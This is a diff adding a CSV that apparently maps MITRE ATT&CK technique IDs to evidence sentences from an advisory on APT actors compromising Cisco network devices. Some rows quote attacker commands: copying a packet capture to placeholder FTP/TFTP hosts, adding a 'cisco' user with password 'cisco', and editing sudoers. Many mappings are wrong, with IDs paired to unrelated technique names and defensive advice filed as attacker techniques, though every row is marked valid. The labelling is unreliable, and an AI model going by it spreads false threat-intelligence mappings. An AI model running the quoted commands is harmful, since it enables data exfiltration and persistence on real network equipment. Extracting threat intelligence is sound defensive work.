@@ -1,0 +1,20 @@
+technique_id,technique_name,evidence,chunk,valid_id,evidence_found
+T1021.004,Port Opening,"The SSH services were established on high, non-default Transmission Control Protocol (TCP) ports using the port numbering scheme of 22x22 or xxx22, though port patterns may vary across intrusions.",6,True,True
+T1021.005,Port Opening,Note: HTTP servers have been observed using the port numbering scheme of 18xxx.,6,True,True
+T1021.008,Port Opening,SSH activity from remote or local IP addresses.,6,True,True
+T1059.001,Command and Scripting Interpreter: Remote Execution,"Running commands in an on-box Linux container on supported Cisco networking devices to stage tools, process data locally, and move laterally within the environment.",7,True,True
+T1059.001,Execution via External Binary,execute Python and other 64-bit Linux applications,8,True,True
+T1098.004,Exfiltration Over Alternative Protocol,"The APT actors collect traffic at Layer 2 or 3 (depending on the protocol used), largely from Cisco IOS devices; however, targeting of other device types is also likely.",9,True,True
+T1021.001,Tunneling,Updating routing tables to route traffic to actor-controlled infrastructure.,10,True,True
+T1021.001,Tunneling,Disabling logging and/or disabling sending logs to central servers.,10,True,True
+T1021.001,Tunneling,Stopping/starting event logging on network devices.,10,True,True
+T1005,Lateral Movement,"TACACS+ traffic is used for authentication, often for administration of network equipment and including highly privileged network administrators accounts and credentials, likely enabling the actors to compromise additional accounts and perform lateral movement.",11,True,True
+T1020.001,Exfiltration Over Alternative Protocol,copy bootflash:tac.pcap ftp://<domain/service>:*@<IP> Exfiltration copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,True,True
+T1098.004,Privilege Escalation via Sudo,"service sshd_operns start Starting the sshd_operns service
+useradd cisco password cisco Adding a new user
+sudo vi /etc/sudoers Adding the new user to sudoers
+chmod 4755 /usr/bin/sudo As 4755 is the default permissions for sudo, it is unclear why the actors executed this command",12,True,True
+T1059.001,Command and Scripting Interpreter: Remote or Local,"use of chvrf (running commands under a different VRF) and, on NX-OS, use of dohost (container invoking host CLI).",14,True,True
+T1020.001,Data from Local System,"Check any available file directories that may exist (flash, non-volatile random-access memory [NVRAM], system, etc.) for non-standard files.",15,True,True
+T1021.001,Data from Local System,"Check any available file directories that may exist (flash, non-volatile random-access memory [NVRAM], system, etc.) for non-standard files.",15,True,True
+T1027.001,Data from Local System,"Check any available file directories that may exist (flash, non-volatile random-access memory [NVRAM], system, etc.) for non-standard files.",15,True,True
